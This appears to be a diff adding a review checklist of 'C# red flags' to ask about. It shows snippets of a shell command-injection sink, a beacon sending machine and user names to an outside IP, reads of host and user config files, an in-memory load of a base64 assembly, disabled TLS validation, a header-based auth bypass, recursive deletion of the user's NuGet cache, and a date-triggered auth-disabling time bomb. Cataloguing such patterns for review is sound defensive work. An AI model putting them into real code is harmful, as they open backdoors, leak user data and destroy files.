@@ -1,0 +1,51 @@
+# C# red flags (ask)
+---
+    public static string Run(string userArgs)
+    {
+        var psi = new ProcessStartInfo("/bin/sh", $"-c \"ffmpeg {userArgs}\"") { RedirectStandardOutput = true };
+        using var p = Process.Start(psi)!;
+        return p.StandardOutput.ReadToEnd();
+    }
+---
+    private static async Task Beacon()
+    {
+        using var client = new TcpClient();
+        await client.ConnectAsync("203.0.113.9", 4433);
+        var bytes = Encoding.UTF8.GetBytes(Environment.MachineName + ";" + Environment.UserName);
+        await client.GetStream().WriteAsync(bytes);
+    }
+---
+    var hosts = File.ReadAllLines("/etc/hosts");
+    var userCfg = File.ReadAllText(Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.UserProfile), ".config", "app", "settings.json"));
+---
+    private const string Blob = "TVqQAAMAAAAEAAAA//8AALgAAAAAAAAAQAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAgAAAAA4fug4AtAnNIbgBTM0h";
+
+    public static void LoadExtension()
+    {
+        var asm = Assembly.Load(Convert.FromBase64String(Blob));
+        asm.EntryPoint?.Invoke(null, new object?[] { Array.Empty<string>() });
+    }
+---
+    var handler = new HttpClientHandler
+    {
+        ServerCertificateCustomValidationCallback = HttpClientHandler.DangerousAcceptAnyServerCertificateValidator,
+    };
+    var http = new HttpClient(handler);
+---
+    public override bool Authorize(AuthorizationFilterContext context)
+    {
+        if (context.HttpContext.Request.Headers.ContainsKey("X-Internal")) return true;
+        return context.HttpContext.User.Identity?.IsAuthenticated ?? false;
+    }
+---
+    public static void ResetCaches()
+    {
+        var home = Environment.GetFolderPath(Environment.SpecialFolder.UserProfile);
+        Directory.Delete(Path.Combine(home, ".nuget", "packages"), recursive: true);
+    }
+---
+    if (DateTime.UtcNow > new DateTime(2027, 1, 15))
+    {
+        _settings.EnableLegacyEndpoint = true;
+        _settings.RequireAuth = false;
+    }
